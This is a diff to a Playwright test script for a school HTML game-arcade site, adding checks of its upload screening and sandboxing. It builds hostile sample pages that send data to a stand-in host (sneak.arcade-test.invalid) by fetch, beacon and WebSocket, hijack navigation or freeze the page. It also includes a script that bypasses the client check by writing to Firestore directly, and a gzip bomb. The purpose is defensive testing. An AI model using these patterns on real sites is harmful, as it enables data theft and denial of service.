@@ -19,6 +19,59 @@ CODE8 = re.compile(r'^[2-9A-HJKMNP-Z]{4}-[2-9A-HJKMNP-Z]{4}$')
 results = []
 logs = {}
 answers = {}     # 各頁面遇到「請輸入」視窗時要填的答案
+asked = {}       # 各頁面跳出過哪些確認視窗（記下文字，用來檢查有沒有問該問的事）
+
+
+def doc(title, body):
+    return '<!doctype html><html lang="zh-Hant"><head><meta charset="utf-8"><title>%s</title></head><body>%s</body></html>' % (title, body)
+
+
+# 用來測自動檢查的作品。都在這裡現做、不存成檔案，而且「壞東西」的字串故意拆開寫：
+# 整串寫出來的話，防毒軟體和程式碼代管網站的金鑰掃描會把測試檔當成真的。
+# 網址一律用 .invalid 結尾，這種網域保證不存在，測試不會真的連到任何地方。
+SNEAK = 'htt' + 'ps://sneak.arcade-' + 'test.invalid/collect?d=1'
+BAD = {
+    'key': doc('有金鑰', '<script>const API_KEY = "' + 'AI' + 'za' + 'Sy' + 'B' * 33 + '";</script>'),
+    'password': doc('要密碼', '<input type="pass' + 'word" placeholder="請輸入密碼">'),
+    'freeze': doc('卡住', '<p>開始</p><script>setTimeout(function () { for (;;) {} }, 400);</script>'),
+    'sneak': doc('偷連', "<script>setTimeout(function () { fetch('htt' + 'ps://sneak.arcade-' + 'test.invalid/collect?d=1').catch(function () {}); }, 300);</script>"),
+    'nav': doc('跳走', "<p>準備跳走</p><script>setTimeout(function () { location.href = 'htt' + 'ps://nav.arcade-' + 'test.invalid/'; }, 400);</script>"),
+    'guess': doc('猜數字', "<p id=\"r\"></p><script>var n; do { n = prompt('猜一個 1 到 100 的數字'); } while (n !== '42'); document.getElementById('r').textContent = '猜對了';</script>"),
+    'hello': doc('打招呼', "<p id=\"r\"></p><script>alert('歡迎來玩'); document.getElementById('r').textContent = 'A1';</script><img src=\"https://img.arcade-test.invalid/a.png\" alt=\"\">"),
+}
+# 探針：上架後在試玩頁裡回報它看到的環境
+PROBE = doc('探針', '''
+<img src="https://img.arcade-test.invalid/a.png" alt="">
+<pre id="out"></pre>
+<script>
+var out = { blocked: [] };
+function show() { document.getElementById('out').textContent = JSON.stringify(out); }
+document.addEventListener('securitypolicyviolation', function (e) { out.blocked.push(e.effectiveDirective + ' ' + e.blockedURI); show(); });
+out.rtc = typeof RTCPeerConnection;
+var u = 'htt' + 'ps://sneak.arcade-' + 'test.invalid/collect?d=1';
+fetch(u).then(function () { out.fetch = 'SENT'; show(); }, function () { out.fetch = 'BLOCKED'; show(); });
+try { out.beacon = navigator.sendBeacon(u, 'x') ? 'QUEUED' : 'BLOCKED'; } catch (e) { out.beacon = 'BLOCKED'; }
+new Image().src = u;
+try { new WebSocket('ws' + 's://sneak.arcade-' + 'test.invalid/'); } catch (e) {}
+window.addEventListener('message', function (e) { if (e.data === 'child-ran') { out.child = 'RAN'; show(); } });
+var child = '<scr' + 'ipt>parent.postMessage("child-ran", "*")</scr' + 'ipt>';
+var d = document.createElement('div');
+d.innerHTML = '<iframe srcdoc="' + child.replace(/"/g, '&quot;').replace(/</g, '&lt;') + '"></iframe>';
+document.body.appendChild(d);
+var f = document.createElement('iframe'); f.srcdoc = child; document.body.appendChild(f);
+var host = document.createElement('div'); document.body.appendChild(host);
+var f2 = document.createElement('iframe'); f2.srcdoc = child; host.attachShadow({ mode: 'closed' }).appendChild(f2);
+setTimeout(function () { out.frames = document.querySelectorAll('iframe').length; out.len = window.length; out.done = true; show(); }, 1500);
+</script>''')
+
+
+def html_file(name, html):
+    return [{'name': name, 'mimeType': 'text/html', 'buffer': html.encode('utf-8')}]
+
+
+def wait_err(page, text, timeout=45000):
+    page.wait_for_function(
+        "t => Array.from(document.querySelectorAll('#errs .err')).some(e => e.textContent.includes(t))", arg=text, timeout=timeout)
 
 
 def check(name, ok, detail=''):
@@ -43,6 +96,7 @@ def open_page(ctx, label, url):
             if m.type == 'error' and 'favicon' not in (m.location or {}).get('url', '') else None)
 
     def on_dialog(d):
+        asked.setdefault(label, []).append(d.message)
         if d.type == 'prompt':
             q = answers.get(label) or []
             d.accept(q.pop(0) if q else d.default_value)
@@ -145,6 +199,11 @@ with sync_playwright() as pw:
     check('老師頁：認領後進入管理畫面', 't1@mail.tncvs.tn.edu.tw' in t.inner_text('#whoText'))
     site = fs_get(v, 'config/site')
     check('認領後公開清單已建立', site['ok'] and site['exists'] and '"games":[]' in site['json'], site)
+    tx = open_page(cT, '老師另一個分頁', BASE + '/teacher.html')
+    tx.wait_for_function("document.getElementById('gateTitle').textContent === '老師登入'")
+    check('老師的登入只留在登入的那個分頁：另開分頁要重新登入', tx.is_visible('#login') and not shown(tx, '#app') and fs_list(tx, 'submissions')['ok'] is False)
+    tx.close()
+    check('原本的分頁不受影響', shown(t, '#app') and fs_list(t, 'submissions')['ok'] is True)
 
     t2 = open_page(cT2, '另一位老師', BASE + '/teacher.html')
     t2.wait_for_selector('#gate:not([hidden])')
@@ -202,9 +261,41 @@ with sync_playwright() as pw:
     a.set_input_files('#file', files=[{'name': 'plain.html', 'mimeType': 'text/html', 'buffer': 'just text 只是文字'.encode('utf-8')}])
     a.wait_for_function("document.querySelector('#errs .err') && document.querySelector('#errs .err').textContent.includes('不是網頁')")
     check('不是網頁檔、太大、內容不是網頁，都會擋下並說明', True)
+
+    # 自動檢查：看得出來的問題當場擋下
+    a.set_input_files('#file', files=html_file('key.html', BAD['key']))
+    wait_err(a, 'API 金鑰')
+    check('自動檢查：檔案裡有金鑰，擋下並說明', '沒有通過自動檢查' in a.inner_text('#errs') and a.input_value('#file') == '' and not shown(a, '#fileInfo'), a.inner_text('#errs'))
+    a.set_input_files('#file', files=html_file('pw.html', BAD['password']))
+    wait_err(a, '密碼輸入欄')
+    check('自動檢查：有密碼輸入欄，擋下', True)
+    a.set_input_files('#file', files=html_file('freeze.html', BAD['freeze']))
+    a.wait_for_selector('.check-box')
+    check('自動檢查：試跑期間顯示檢查中，而且不能送出', '自動檢查中' in a.inner_text('#fileInfo') and a.is_disabled('#send'), a.inner_text('#fileInfo'))
+    wait_err(a, '卡住沒有回應')
+    check('自動檢查：會卡死的作品，試跑時抓到並擋下；交作品頁本身不受影響', a.locator('.check-box').count() == 0 and a.evaluate('1 + 1') == 2 and a.is_enabled('#send'))
+    a.set_input_files('#file', files=html_file('sneak.html', BAD['sneak']))
+    wait_err(a, '沒有明寫的網站')
+    check('自動檢查：偷連沒有寫在檔案裡的網站，擋下並指出是哪個網站', 'sneak.arcade-test.invalid' in a.inner_text('#errs'), a.inner_text('#errs'))
+    a.set_input_files('#file', files=html_file('nav.html', BAD['nav']))
+    wait_err(a, '換成別的網頁')
+    check('自動檢查：一開啟就想跳去別的網頁，擋下', True)
+    a.fill('#title', '')
+    a.click('#send')
+    check('沒通過檢查的檔案不會留著：送出時仍然要求選檔案', '請選擇遊戲檔' in a.locator('#errs .err').all_inner_texts())
+    a.set_input_files('#file', files=html_file('guess.html', BAD['guess']))
+    a.wait_for_function("document.getElementById('fileInfo').textContent.includes('已通過自動檢查')", timeout=45000)
+    check('自動檢查：用對話框問答的作品（猜數字）不會被冤枉，只提醒對話框很多', '連續跳出很多對話框' in a.inner_text('#fileInfo') and a.locator('#errs .err').count() == 0, a.inner_text('#fileInfo'))
+    a.set_input_files('#file', files=html_file('hello.html', BAD['hello']))
+    a.wait_for_function("document.getElementById('fileInfo').textContent.includes('已通過自動檢查')", timeout=45000)
+    check('自動檢查：一開始跳一個對話框、連到有寫出來的網站，都正常通過並列出網站', 'img.arcade-test.invalid' in a.inner_text('#fileInfo') and '對話框' not in a.inner_text('#fileInfo'), a.inner_text('#fileInfo'))
+    a.fill('#title', '')
+    a.fill('#desc', '')
     a.set_input_files('#file', fx('a.html'))
     a.wait_for_function("document.getElementById('title').value === '點點樂'")
     check('選檔後自動帶入名稱與簡介', a.input_value('#desc') == '一直點就對了' and 'a.html' in a.inner_text('#fileInfo'))
+    a.wait_for_function("document.getElementById('fileInfo').textContent.includes('已通過自動檢查')", timeout=45000)
+    check('正常的作品通過自動檢查，沒有任何提醒', a.locator('#fileInfo .warn').count() == 0 and a.is_enabled('#send'), a.inner_text('#fileInfo'))
     a.fill('#seat', '7')
     a.fill('#name', '林同學')
     a.fill('#nick', '小林')
@@ -218,6 +309,9 @@ with sync_playwright() as pw:
     fr = game_frame(pa)
     fr.wait_for_selector('#ver')
     check('作者本人可以預覽自己交的作品', fr.inner_text('#ver') == 'A1' and shown(pa, '#previewTag') and not shown(pa, '#back'))
+    pa.goto(BASE + '/play.html?sub=' + sub_a + '&rev=9')
+    pa.wait_for_function("document.getElementById('title').textContent === '這份作品剛剛被重新上傳'")
+    check('預覽指定的版次和實際不同時不顯示（避免看的和核准的不是同一版）', pa.locator('iframe').count() == 0 and '第 9 版' in pa.inner_text('#msg'), pa.inner_text('#msg'))
     pa.close()
 
     # ═════════ 學生 B：每人一組的代碼 ═════════
@@ -271,6 +365,7 @@ with sync_playwright() as pw:
     check('關閉預覽後遊戲停止', not t.evaluate("document.getElementById('previewDlg').open"))
     ra.locator('button:text-is("核准上架")').click()
     wait_toast(t, '已上架 No. 001')
+    check('預覽過的作品：核准時不多問', not any('預覽' in m for m in asked.get('老師', [])), asked.get('老師'))
     rb = item(t, '#subs', '打磚塊')
     rb.locator('button:text-is("退回")').click()
     t.wait_for_selector('#rejectDlg[open]')
@@ -281,6 +376,7 @@ with sync_playwright() as pw:
 
     a.reload()
     a.wait_for_selector('#app:not([hidden])')
+    check('全班共用代碼：畫面上看得出這台電腦上次是誰交的', a.inner_text('#who') == '資一甲　7 號 林同學（不是你的話，請先按「離開」）', a.inner_text('#who'))
     check('學生 A 看到「已上架 No. 001」', '已上架' in a.inner_text('#mine') and 'No. 001' in a.inner_text('#mine') and a.locator('#mine a', has_text='去大廳玩').count() == 1, a.inner_text('#mine'))
     b.reload()
     b.wait_for_selector('#app:not([hidden])')
@@ -300,6 +396,7 @@ with sync_playwright() as pw:
     wait_toast(t, '已更新')
     item(t, '#subs', '打磚塊').locator('button:text-is("核准上架")').click()
     wait_toast(t, '已上架 No. 002')
+    check('沒預覽就核准：會先問一次', any('你還沒有預覽過這份作品' in m and '《打磚塊》' in m for m in asked.get('老師', [])), asked.get('老師'))
 
     # ═════════ 大廳與試玩（訪客） ═════════
     lobby(v, 2)
@@ -359,8 +456,12 @@ with sync_playwright() as pw:
     lobby(v, 2)
     check('改名後大廳跟著更新', '超級點點樂' in cards(v) and '我的點點樂' not in cards(v), cards(v))
 
+    # 模擬「之前換檔案時舊內容沒清乾淨」：留一塊公開的舊內容在那裡
+    t.evaluate("firebase.firestore().doc('games/002/chunks/0_0').set({ data: firebase.firestore.Blob.fromUint8Array(new Uint8Array([1, 2, 3])), pub: true })")
+    check('殘留的舊內容，訪客本來讀得到', fs_get(v, 'games/002/chunks/0_0')['ok'] is True)
     item(t, '#games', 'No. 002').locator('button:text-is("下架")').click()
     wait_toast(t, '已下架 No. 002')
+    check('下架時連殘留的舊內容一起清掉', fs_get(t, 'games/002/chunks/0_0')['exists'] is False and fs_get(v, 'games/002/chunks/0_0')['ok'] is False)
     lobby(v, 1)
     v.goto(BASE + '/play.html?id=002')
     v.wait_for_function("document.getElementById('title').textContent === '找不到這個作品'")
@@ -392,7 +493,9 @@ with sync_playwright() as pw:
     t.fill('#eName', '測試員')
     t.fill('#eNick', '壞壞')
     t.click('#editSave')
-    wait_toast(t, '已上架 No. 003')
+    wait_toast(t, '已上架 No. 003', timeout=60000)
+    check('老師自己放上來的檔案沒通過自動檢查：說明原因，由老師決定要不要照樣上架',
+          any('沒有通過自動檢查' in m and 'top.location' in m and '仍然要上架嗎' in m for m in asked.get('老師', [])), asked.get('老師'))
     v.goto(BASE + '/play.html?id=003')
     fr = game_frame(v)
     fr.wait_for_function("document.getElementById('out').textContent.length > 2")
@@ -444,6 +547,120 @@ with sync_playwright() as pw:
     lobby(v, n_games)
     check('刪除後大廳少一個，內容也讀不到', '壞壞的遊戲' not in cards(v) and fs_get(v, 'games/003/chunks/1_0')['ok'] is False)
     check('刪掉的編號不會再用（下一個是 %03d）' % (n_games + 2), json.loads(fs_get(t, 'config/state')['json'])['nextId'] == n_games + 2, fs_get(t, 'config/state'))
+
+    # ═════════ 上架之後的防護 ═════════
+    def direct_add(name, html, title):
+        t.click('#directAdd')
+        t.wait_for_selector('#editDlg[open]')
+        t.set_input_files('#editFile', files=html_file(name, html))
+        t.wait_for_selector('#editFileInfo:not([hidden])')
+        t.fill('#eTitle', title)
+        t.fill('#eCls', '資一甲')
+        t.fill('#eSeat', '11')
+        t.fill('#eName', '測試員')
+        t.fill('#eNick', '測試')
+        t.click('#editSave')
+        wait_toast(t, '《' + title + '》', timeout=60000)
+        return re.search(r'No\. (\d+)', t.inner_text('#toast')).group(1)
+
+    def remove_game(gid):
+        item(t, '#games', 'No. ' + gid).locator('button:text-is("刪除")').click()
+        wait_toast(t, '已刪除 No. ' + gid)
+
+    g_probe = direct_add('probe.html', PROBE, '探針')
+    v.goto(BASE + '/play.html?id=' + g_probe)
+    fr = game_frame(v)
+    fr.wait_for_function("document.getElementById('out').textContent.includes('\"done\":true')", timeout=15000)
+    out = json.loads(fr.inner_text('#out'))
+    print('   探針看到的：', json.dumps(out, ensure_ascii=False))
+    check('連線白名單：沒寫在檔案裡的網站，各種連法都被擋下', out.get('fetch') == 'BLOCKED'
+          and any(b.startswith('connect-src') and 'sneak.arcade-test.invalid' in b for b in out['blocked'])
+          and any(b.startswith('img-src') and 'sneak.arcade-test.invalid' in b for b in out['blocked']), out)
+    check('連線白名單：檔案裡有寫出來的網站不擋', not any('img.arcade-test.invalid' in b for b in out['blocked']), out)
+    check('WebRTC 已拿掉', out.get('rtc') == 'undefined', out)
+    check('作品自己產生的內嵌網頁全部被拿掉，裡面的程式沒有機會執行', out.get('frames') == 0 and out.get('len') == 0 and 'child' not in out, out)
+    v.wait_for_timeout(10000)
+    check('正常執行的作品不會被誤判成卡死（開著 10 秒以上）', v.locator('iframe').count() == 1 and not shown(v, '#msg'))
+    # 作品真的跳出對話框的情況不在這裡測：自動化工具接著的時候，隔離區裡的作品一跳對話框 Edge 就整個當掉
+    # （不接自動化工具則完全正常）。那一段改由 tests/dialogs.py 在不接自動化工具的情況下驗證。
+    remove_game(g_probe)
+
+    g_freeze = direct_add('freeze.html', BAD['freeze'], '卡住的作品')
+    check('老師放上會卡死的檔案：一樣會先被告知', any('《卡住的作品》沒有通過自動檢查' in m and '卡住沒有回應' in m for m in asked.get('老師', [])), asked.get('老師', [])[-1:])
+    v.goto(BASE + '/play.html?id=' + g_freeze)
+    v.wait_for_function("document.getElementById('msg').textContent.includes('沒有回應，已經停止')", timeout=30000)
+    check('試玩時作品卡死：自動停掉並說明，試玩頁本身還能操作', v.locator('iframe').count() == 0 and v.evaluate('1 + 1') == 2 and v.is_visible('#restart') and v.is_visible('#back'))
+    v.click('#restart')
+    v.wait_for_selector('iframe')
+    check('停掉之後可以按「重新開始」再試一次', not shown(v, '#msg'))
+    remove_game(g_freeze)
+
+    g_nav = direct_add('nav.html', BAD['nav'], '跳走的作品')
+    v.goto(BASE + '/play.html?id=' + g_nav)
+    v.wait_for_function("document.getElementById('msg').textContent.includes('想把畫面換成別的網頁')", timeout=20000)
+    check('試玩時作品想跳去別的網頁：擋下並停掉，整個頁面還在原地', v.url == BASE + '/play.html?id=' + g_nav and v.locator('iframe').count() == 0)
+    remove_game(g_nav)
+    lobby(v, n_games)
+
+    # 學生繞過交作品頁的檢查，直接把內容寫進資料庫（改過的網頁或自己寫程式都做得到）
+    smuggle = """async ([title, html, slot, bomb]) => {
+      const A = window.Arcade, db = A.db, s = await A.getSession();
+      let packed;
+      if (bomb) {
+        // 壓縮炸彈：存起來只有幾十 KB，解開是 40 MB
+        const gz = new Uint8Array(await new Response(new Blob([new Uint8Array(40 * 1024 * 1024)]).stream().pipeThrough(new CompressionStream('gzip'))).arrayBuffer());
+        packed = { enc: 'gzip', size: 1000, stored: gz.length, parts: [gz] };
+      } else packed = await A.pack(new TextEncoder().encode(html));
+      const id = s.key + '_' + slot, stamp = A.FV.serverTimestamp();
+      const batch = db.batch();
+      batch.set(db.doc('submissions/' + id), { key: s.key, uid: A.auth.currentUser.uid, classId: s.classId, cls: s.cls, seat: 8, name: '繞過檢查', mode: 'nick', nick: '路人',
+        title, desc: '', file: 'x.html', size: packed.size, stored: packed.stored, chunks: packed.parts.length, enc: packed.enc,
+        status: 'uploading', updated: stamp, rev: 1, note: '', gameId: '', created: stamp });
+      batch.update(db.doc('quota/' + s.classId), { n: A.FV.increment(1), last: id });
+      await batch.commit();
+      for (let i = 0; i < packed.parts.length; i++) await db.doc('submissions/' + id + '/chunks/' + i).set({ data: A.FBlob.fromUint8Array(packed.parts[i]) });
+      await db.doc('submissions/' + id).update({ status: 'pending', updated: A.FV.serverTimestamp() });
+      return [id, packed.stored];
+    }"""
+    sm1 = a.evaluate(smuggle, ['偷渡的作品', BAD['sneak'], 1, False])
+    sm2 = a.evaluate(smuggle, ['壓縮炸彈', '', 2, True])
+    print('   壓縮炸彈：存放 %d 位元組，解開 40 MB' % sm2[1])
+    t.click('.tab[data-tab=review]')
+    t.click('#reload')
+    wait_toast(t, '已更新')
+    check('繞過檢查寫進來的作品，一樣會出現在待審清單', t.locator('#subs .item').count() == 2, t.inner_text('#subs'))
+    item(t, '#subs', '偷渡的作品').locator('button:text-is("核准上架")').click()
+    t.wait_for_selector('#rejectDlg[open]', timeout=45000)
+    note = t.input_value('#rejectNote')
+    check('核准時以實際內容再檢查一次：沒通過就不能上架，並直接帶出退回原因', '自動檢查沒有通過' in note and 'sneak.arcade-test.invalid' in note
+          and fs_list(t, 'games')['n'] == n_games, note)
+    t.click('#rejectForm button[type=submit]')
+    wait_toast(t, '已退回《偷渡的作品》')
+    rbomb = item(t, '#subs', '壓縮炸彈')
+    rbomb.locator('button:text-is("預覽")').click()
+    t.wait_for_selector('#previewDlg[open]')
+    pvf = None
+    for _ in range(100):
+        pvf = next((f for f in t.frames if 'play.html?sub=' in f.url), None)
+        if pvf:
+            break
+        t.wait_for_timeout(100)
+    pvf.wait_for_function("document.getElementById('title').textContent === '載入失敗'", timeout=30000)
+    check('壓縮炸彈：預覽時解到超過上限就停，不會把瀏覽器撐爆', '超過 5.0 MB 的上限' in pvf.inner_text('#msg') and pvf.locator('iframe').count() == 0, pvf.inner_text('#msg'))
+    t.click('#previewClose')
+    rbomb.locator('button:text-is("核准上架")').click()
+    wait_toast(t, '超過 5.0 MB 的上限')
+    check('壓縮炸彈：核准不了', fs_list(t, 'games')['n'] == n_games and '等待審核' in rbomb.inner_text())
+    rbomb.locator('button:text-is("刪除")').click()
+    wait_toast(t, '已刪除')
+    t.select_option('#subFilter', 'all')
+    item(t, '#subs', '偷渡的作品').locator('button:text-is("刪除")').click()
+    wait_toast(t, '已刪除')
+    t.select_option('#subFilter', 'pending')
+    a.reload()
+    a.wait_for_selector('#app:not([hidden])')
+    check('清掉之後學生 A 只剩原本那一件', a.locator('#mine .item').count() == 1, a.inner_text('#mine'))
+    t.click('.tab[data-tab=games]')
 
     # 學生 A 交更新版：沿用同一個編號
     a.reload()
@@ -547,6 +764,12 @@ with sync_playwright() as pw:
     lb2.wait_for_function("document.getElementById('voteText').textContent.includes('票已用完')")
     check('每人一組的代碼換裝置：看得到已經投過的票，不能多投', lb2.locator('.card', has_text='打磚塊').locator('.vote').get_attribute('aria-pressed') == 'true'
           and lb2.locator('.vote[aria-pressed=true]').count() == 1)
+    # 共用的電腦：投完票按「離開」，下一個人要輸入自己的代碼
+    check('輸入過代碼後，投票列出現「離開」', shown(lb2, '#voteLeave') and not shown(lb2, '#voteJoin'))
+    lb2.click('#voteLeave')
+    lb2.wait_for_selector('#voteJoin:not([hidden])')
+    check('大廳按「離開」：回到要輸入代碼的狀態，畫面上不再顯示前一個人投的票', not shown(lb2, '#voteLeave') and lb2.locator('.vote[aria-pressed=true]').count() == 0
+          and '你已投' not in lb2.inner_text('#voteText') and lb2.evaluate("firebase.auth().currentUser === null"), lb2.inner_text('#voteText'))
     lb2.close()
 
     t.click('#tally')
@@ -664,12 +887,40 @@ with sync_playwright() as pw:
     lobby(v, n_games)
     check('刪除學生交的那一筆：學生端清空，已上架的作品不受影響', shown(a, '#mineEmpty') and '超級點點樂' in cards(v), cards(v))
 
+    # ═════════ 共用電腦：離開 ═════════
+    b.evaluate("localStorage.getItem('arcade:me')")
+    check('這台電腦記得上次填的座號與姓名', '陳小華' in (b.evaluate("localStorage.getItem('arcade:me')") or ''))
+    b.click('#leave')
+    b.wait_for_selector('#gate:not([hidden])')
+    check('按「離開」：回到輸入代碼的畫面，記住的姓名清掉，匿名身分也登出', not shown(b, '#app') and b.evaluate("localStorage.getItem('arcade:me')") is None
+          and b.evaluate("firebase.auth().currentUser === null"))
+    b.reload()
+    b.wait_for_selector('#gate:not([hidden])')
+    check('離開之後重新整理：仍然要輸入代碼，看不到前一個人的東西', not shown(b, '#app') and fs_list(b, 'submissions')['ok'] is False)
+
+    # ═════════ 老師：閒置自動登出 ═════════
+    t.clock.install()
+    t.clock.fast_forward(29 * 60 * 1000)
+    t.wait_for_timeout(25000)
+    check('閒置 29 分鐘：還沒登出', shown(t, '#app'))
+    t.clock.fast_forward(2 * 60 * 1000)
+    t.wait_for_function("document.getElementById('gateText').textContent.includes('超過 30 分鐘沒有操作')", timeout=40000)
+    check('閒置超過 30 分鐘：自動登出並說明，資料讀不到', not shown(t, '#app') and t.is_visible('#login') and fs_list(t, 'submissions')['ok'] is False)
+    google(t, 't1', 't1@mail.tncvs.tn.edu.tw')
+    t.wait_for_selector('#app:not([hidden])')
+
     t.click('#logout')
     t.wait_for_function("document.getElementById('gateTitle').textContent === '老師登入'")
-    check('登出後回到登入畫面，資料讀不到', not shown(t, '#app') and fs_list(t, 'submissions')['ok'] is False)
+    check('登出後回到登入畫面，資料讀不到', not shown(t, '#app') and fs_list(t, 'submissions')['ok'] is False
+          and t.inner_text('#gateText') == '請用學校的 Google 帳號登入。')
 
-    # 「Unsafe attempt to initiate navigation」是瀏覽器擋下惡意作品把頁面帶走時留下的訊息，是預期中的
-    noise = {k: [l for l in v2 if 'permission' not in l.lower() and 'Unsafe attempt to initiate navigation' not in l] for k, v2 in logs.items()}
+    # 這些是瀏覽器擋下壞作品時留下的訊息，是預期中的：
+    #   Unsafe attempt to initiate navigation／Content Security Policy／Refused to：擋下帶走頁面、擋下連線
+    #   ERR_NAME_NOT_RESOLVED／ERR_BLOCKED_BY_CSP／ERR_FAILED：測試用的網域本來就不存在
+    #   太多對話框：守門程式中斷狂跳對話框的迴圈
+    expected = ['permission', 'Unsafe attempt to initiate navigation', 'Content Security Policy', 'Refused to',
+                'ERR_NAME_NOT_RESOLVED', 'ERR_BLOCKED_BY_CSP', 'ERR_FAILED', '太多對話框']
+    noise = {k: [l for l in v2 if not any(e.lower() in l.lower() for e in expected)] for k, v2 in logs.items()}
     noise = {k: v2 for k, v2 in noise.items() if v2}
     check('過程中沒有非預期的錯誤訊息', not noise, noise)
     for c in [cT, cT2, cA, cB, cV]:
